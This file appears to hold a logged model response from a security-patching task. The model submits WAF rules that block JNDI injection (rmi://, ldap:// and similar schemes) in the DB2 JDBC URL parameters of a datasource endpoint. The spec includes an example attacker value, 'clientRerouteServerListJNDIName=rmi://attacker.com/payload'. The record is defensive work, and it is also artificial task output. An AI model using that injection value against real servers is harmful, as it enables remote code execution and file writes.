@@ -1,0 +1,99 @@
+{
+ "request_sha256": "65bcb83eaf3d7a6b4cb2a7cf9922151b3a585a37975d3d71b4bd0b04f615b8f4",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "submit_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker supplies a DB2 JDBC URL or extraParams containing a JNDI reference (rmi://, ldap://, etc.) that triggers AspectJWeaver deserialization and arbitrary file write on the server.",
+          "invariant": "DB2 datasource configuration must never contain JNDI protocol handlers (rmi, ldap, ldaps, iiop, corba) in any user-controlled parameter that becomes part of the JDBC URL.",
+          "attacker_inputs": "POST/PUT/PATCH to datasource configuration endpoint with form/JSON body containing type=db2 and either extraParams or jdbcUrl field containing JNDI parameters like clientRerouteServerListJNDIName=rmi://attacker.com/payload.",
+          "legitimate_traffic": "Authenticated users creating or updating DB2 datasources with normal JDBC parameters (host, port, database, schema, standard DB2 properties like currentSchema, securityMechanism, etc.). No JNDI protocols in any field.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "form_body",
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in Db2.java adds a blocklist for 'rmi' in the constructed JDBC URL (case-insensitive). This rule blocks the same capability at the edge: when creating/updating a DB2 datasource, reject any extraParams containing JNDI protocol schemes (rmi, ldap, ldaps, iiop, corba) which are the vectors for JNDI injection. Uses ARGS:extraParams which matches the parsed parameter from form or JSON body.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:extraParams",
+             "operator": "rx",
+             "value": "(?i)(rmi|ldap|ldaps|iiop|corba)\\s*:",
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "The DB2 JDBC parameter clientRerouteServerListJNDIName (and similar JNDI-related parameter names) are the specific vectors shown in the advisory. Block these parameter names appearing anywhere in the request when they contain JNDI protocols. Uses ARGS_NAMES to detect the parameter name and ARGS to check its value.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS_NAMES",
+             "operator": "rx",
+             "value": "(?i)jndi",
+             "transforms": [
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS",
+             "operator": "rx",
+             "value": "(?i)(rmi|ldap|ldaps|iiop|corba)\\s*:",
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call-0558a0d2-02cc-488b-871b-dc99680a173f"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 15731,
+   "candidatesTokenCount": 742,
+   "thoughtsTokenCount": 64
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
